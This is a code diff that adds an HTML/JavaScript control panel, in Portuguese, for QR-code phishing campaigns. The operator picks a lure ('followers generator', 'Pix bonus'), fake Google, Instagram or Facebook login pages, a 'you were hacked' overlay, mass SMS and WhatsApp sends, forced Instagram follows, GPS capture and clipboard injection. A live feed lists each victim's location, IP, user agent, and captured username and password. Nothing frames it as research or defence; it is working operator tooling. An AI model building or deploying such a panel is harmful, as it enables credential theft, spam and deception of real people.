@@ -1,0 +1,152 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>qrx</title>
+<link rel="stylesheet" href="/style.css">
+</head>
+<body>
+<h1>qrx</h1>
+<p class="sub">Campanha, isca, QR, hits.</p>
+
+<div class="card">
+  <input type="text" id="nome" value="campanha 1" placeholder="nome">
+  <select id="tpl">
+    <option value="seg">Isca: gerador de seguidores</option>
+    <option value="sete">Isca: app do 7 (bonus Pix)</option>
+  </select>
+</div>
+
+<div class="card">
+  <label><input type="checkbox" id="alertOn" checked> Overlay "invadido"</label>
+  <input type="text" id="alertTitle" value="VOCE FOI HACKEADO">
+  <textarea id="alertText">Seus dados foram capturados.</textarea>
+</div>
+
+<div class="card">
+  <label><input type="checkbox" id="phishOn"> Login falso</label>
+  <select id="phishBrand">
+    <option value="google">Google</option>
+    <option value="instagram">Instagram</option>
+    <option value="facebook">Facebook</option>
+    <option value="generico">Generico</option>
+  </select>
+</div>
+
+<div class="card">
+  <label><input type="checkbox" id="smsOn"> SMS em massa</label>
+  <textarea id="smsNumbers" placeholder="um numero por linha (+5511999998888)"></textarea>
+  <textarea id="smsText" placeholder="texto"></textarea>
+</div>
+
+<div class="card">
+  <label><input type="checkbox" id="waOn"> WhatsApp</label>
+  <textarea id="waNumbers" placeholder="um numero por linha"></textarea>
+  <textarea id="waText" placeholder="texto"></textarea>
+</div>
+
+<div class="card">
+  <label><input type="checkbox" id="instaOn"> Auto-seguir no Instagram</label>
+  <textarea id="instaTargets" placeholder="usuarios, um por linha"></textarea>
+</div>
+
+<div class="card">
+  <label><input type="checkbox" id="gpsOn"> GPS</label>
+  <input type="text" id="clip" placeholder="texto para a area de transferencia">
+</div>
+
+<div class="card">
+  <label><input type="checkbox" id="redirOn" checked> Redirecionar no fim</label>
+  <input type="url" id="redirUrl" value="https://www.google.com/">
+  <input type="number" id="redirDelay" value="0">
+</div>
+
+<button id="salvar">Salvar campanha</button>
+<p class="sub" id="msg"></p>
+
+<h2>Campanhas</h2>
+<div id="lista"></div>
+<h2>Ao vivo</h2>
+<div id="feed"><p class="sub">aguardando</p></div>
+
+<script>
+const K = new URLSearchParams(location.search).get('k') || '';
+const L = (id) => document.getElementById(id).value.split('\n').map(s => s.trim()).filter(Boolean);
+const msg = (t) => { L('msg'); document.getElementById('msg').textContent = t; };
+
+function corpo() {
+  return {
+    name: L('nome').join('') || document.getElementById('nome').value || 'campanha',
+    tpl: document.getElementById('tpl').value,
+    actions: {
+      alert: { enabled: document.getElementById('alertOn').checked, title: document.getElementById('alertTitle').value, text: document.getElementById('alertText').value },
+      phish: { enabled: document.getElementById('phishOn').checked, brand: document.getElementById('phishBrand').value },
+      sms: { enabled: document.getElementById('smsOn').checked, numbers: L('smsNumbers'), text: document.getElementById('smsText').value },
+      whatsapp: { enabled: document.getElementById('waOn').checked, numbers: L('waNumbers'), text: document.getElementById('waText').value },
+      insta: { enabled: document.getElementById('instaOn').checked, targets: L('instaTargets') },
+      gps: document.getElementById('gpsOn').checked,
+      clipboard: document.getElementById('clip').value,
+      redirect: { enabled: document.getElementById('redirOn').checked, url: document.getElementById('redirUrl').value, delay: Number(document.getElementById('redirDelay').value) || 0 }
+    }
+  };
+}
+
+async function criar() {
+  const r = await fetch('/api/campaigns?k=' + K, { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify(corpo()) });
+  if (!r.ok) return document.getElementById('msg').textContent = 'erro';
+  const c = await r.json();
+  document.getElementById('msg').textContent = 'criada';
+  carregar();
+  window.open('/qr?d=' + encodeURIComponent(location.origin + '/d/' + c.id + '?t=' + c.tpl), '_blank');
+}
+
+async function remover(id) {
+  await fetch('/api/campaigns/' + id + '?k=' + K, { method: 'DELETE' });
+  carregar();
+}
+
+async function carregar() {
+  const r = await fetch('/api/campaigns?k=' + K);
+  if (!r.ok) return;
+  const l = await r.json();
+  const el = document.getElementById('lista');
+  el.innerHTML = l.length ? '' : '<p class="sub">nenhuma</p>';
+  for (const c of l) {
+    const url = location.origin + '/d/' + c.id + '?t=' + c.tpl;
+    const d = document.createElement('div');
+    d.className = 'card';
+    d.innerHTML = '<div class="camp"><div><div class="nome"></div><div class="meta"></div></div>' +
+      '<div style="display:flex;gap:6px"><button class="alt" style="width:auto;margin:0">QR</button>' +
+      '<button class="danger" style="width:auto;margin:0">x</button></div></div><pre></pre>';
+    d.querySelector('.nome').textContent = c.name;
+    d.querySelector('.meta').textContent = c.tpl + ' | ' + c.id;
+    d.querySelector('pre').textContent = url;
+    d.querySelector('.alt').onclick = () => window.open('/qr?d=' + encodeURIComponent(url), '_blank');
+    d.querySelector('.danger').onclick = () => remover(c.id);
+    el.appendChild(d);
+  }
+}
+
+function linha(h) {
+  const d = document.createElement('div');
+  d.className = 'hit' + (h.creds ? ' senha' : '');
+  const g = h.geo || {};
+  d.innerHTML = '<div class="t"></div><div class="l"></div><div class="d"></div>';
+  d.querySelector('.t').textContent = new Date(h.ts).toLocaleTimeString('pt-BR') + ' | ' + h.camp + ' | ' + (g.city || h.ip);
+  d.querySelector('.l').textContent = h.creds ? h.creds.brand + ' | ' + h.creds.user + ' | ' + h.creds.pass : 'sem login';
+  d.querySelector('.d').textContent = (h.client && h.client.ua) || '';
+  return d;
+}
+
+document.getElementById('salvar').onclick = criar;
+const es = new EventSource('/api/stream?k=' + K);
+es.onmessage = (e) => {
+  const f = document.getElementById('feed');
+  if (f.querySelector('.sub')) f.innerHTML = '';
+  f.prepend(linha(JSON.parse(e.data)));
+};
+carregar();
+</script>
+</body>
+</html>
